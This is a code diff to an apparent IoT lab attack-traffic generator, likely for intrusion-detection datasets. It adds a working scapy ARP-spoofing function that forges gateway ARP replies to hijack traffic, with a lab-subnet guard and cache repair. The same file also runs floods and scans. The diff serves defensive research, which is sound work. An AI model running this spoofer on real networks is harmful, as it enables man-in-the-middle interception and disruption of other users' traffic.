@@ -11,6 +11,8 @@ benign device's container for the attacker-identity control, ADR-009):
   scan_host  : ICMP echo + implicit ARP sweep of SWEEP_CIDRS (default 10.10.1.0/24 and the broker).
   mqtt_auth_abuse  : repeated MQTT CONNECTs with wrong credentials to the authenticated listener.
   mqtt_topic_abuse : MQTT subscribe/publish to topics the client id is not allowed to use (broker ACL).
+  arp_spoof  : ARP replies that claim ARP_CLAIM_IP (the gateway) for this container's own MAC, to everyone or only to
+               ARP_VICTIM_IP. The right address is sent afterwards; if it cannot be learned first, nothing is sent.
   none       : no attack at all (benign-only control); with ATTACK_BENIGN_PHASE=1 the container
                only runs its benign phases and logs no *_begin/*_end event.
 
@@ -67,6 +69,8 @@ BENIGN_PERIOD_S = float(os.environ.get("BENIGN_PERIOD_S", "2.0"))
 BENIGN_MIX = os.environ.get("BENIGN_MIX", "0") == "1"
 BENIGN_AUTH_EVERY = int(os.environ.get("BENIGN_AUTH_EVERY", "25"))
 COAP_PEER = os.environ.get("COAP_PEER") or BROKER_HOST.rsplit(".", 1)[0] + ".32"       # upstream services: an iot_lan peer would not cross the gateway
+ARP_CLAIM_IP = os.environ.get("ARP_CLAIM_IP") or "10.10.1.254"
+ARP_VICTIM_IP = os.environ.get("ARP_VICTIM_IP", "")         # empty: broadcast
 MODBUS_PEER = os.environ.get("MODBUS_PEER") or BROKER_HOST.rsplit(".", 1)[0] + ".22"
 SPORTS = tuple(int(p) for p in (os.environ.get("ATTACK_SPORTS") or "1024-65535").split("-"))
 SCAN_BIND = bool(os.environ.get("ATTACK_SPORTS"))           # connect() scans pick a kernel port unless a range is set
@@ -373,6 +377,40 @@ def benign_phase(seconds, tag):
     log("benign_phase_stop", phase=tag, publishes=n)
 
 
+def arp_spoof():
+    """Forged ARP replies for DURATION_S, then the true address four times. own_mac in the log is the ground truth."""
+    from scapy.all import ARP, Ether, conf, get_if_hwaddr, getmacbyip, sendp
+
+    own_ip = os.environ.get("OWN_IP", "10.10.1.66")
+    lan = ip_network(os.environ.get("OWN_NET") or own_ip + "/24", strict=False)
+    for ip in filter(None, (ARP_CLAIM_IP, ARP_VICTIM_IP)):   # beyond the own subnet the router's MAC would be learned and "repaired" to
+        if ip_address(ip) not in lan or ip in (own_ip, ARP_CLAIM_IP if ip is ARP_VICTIM_IP else None):
+            raise SystemExit(f"attack.py: {ip} is not another device of the own subnet, nothing sent")
+    own, true = get_if_hwaddr(conf.iface), getmacbyip(ARP_CLAIM_IP)
+    dst = getmacbyip(ARP_VICTIM_IP) if ARP_VICTIM_IP else "ff:ff:ff:ff:ff:ff"
+    if not true or not dst or true == own:
+        log("error", reason="address not resolved, so it could not be repaired; nothing sent", claimed_ip=ARP_CLAIM_IP, victim_ip=ARP_VICTIM_IP)
+        return
+    frames = [0]
+
+    def send(mac):
+        sendp(Ether(src=own, dst=dst) / ARP(op=2, hwsrc=mac, psrc=ARP_CLAIM_IP, hwdst=dst if ARP_VICTIM_IP else mac, pdst=ARP_VICTIM_IP or ARP_CLAIM_IP), verbose=0)
+
+    def forge(_):
+        send(own)
+        frames[0] += 1
+
+    log("arpspoof_begin", claimed_ip=ARP_CLAIM_IP, claimed_mac=true, own_mac=own, victim_ip=ARP_VICTIM_IP or "broadcast", rate_pps=min(RATE_PPS, MAX_PPS))
+    try:
+        paced_loop(paced(RATE_PPS), DURATION_S, forge)
+    finally:
+        log("arpspoof_end", frames=frames[0])
+        for _ in range(4):       # Linux ignores a changed address for 1 s after the last change
+            time.sleep(1.2)
+            send(true)
+        log("arp_repair_sent", claimed_ip=ARP_CLAIM_IP, mac=true)
+
+
 # The subnets the compose files create (default, condition C). New lab networks are added here, not by environment.
 LAB_NETS = tuple(map(ip_network, ("10.10.1.0/24", "10.10.2.0/24", "10.20.31.0/24", "10.20.47.0/24")))
 
@@ -389,7 +427,7 @@ def lab_only(*targets):
 
 
 def main():
-    lab_only(TARGET_IP, SWEEP_CIDRS, BROKER_HOST, COAP_PEER, MODBUS_PEER)
+    lab_only(TARGET_IP, SWEEP_CIDRS, BROKER_HOST, COAP_PEER, MODBUS_PEER, ARP_CLAIM_IP, ARP_VICTIM_IP or ARP_CLAIM_IP)
     log("start", family=ATTACK_FAMILY, start_offset_s=START_OFFSET_S, seed=SEED)
     if BENIGN_PHASE:
         benign_phase(START_OFFSET_S, "before")
@@ -397,7 +435,7 @@ def main():
         time.sleep(START_OFFSET_S)  # the scenario's label_window start_offset_s matches this
     fn = {"flood_tcp": syn_flood, "scan_port": port_scan, "flood_udp": lambda: flood("udp"),
           "flood_icmp": lambda: flood("icmp"), "scan_host": host_sweep, "mqtt_auth_abuse": mqtt_auth_abuse,
-          "mqtt_topic_abuse": mqtt_topic_abuse, "none": lambda: log("no_attack")}.get(ATTACK_FAMILY)
+          "mqtt_topic_abuse": mqtt_topic_abuse, "arp_spoof": arp_spoof, "none": lambda: log("no_attack")}.get(ATTACK_FAMILY)
     if fn is None:
         log("error", reason="unknown ATTACK_FAMILY", family=ATTACK_FAMILY)
     else:
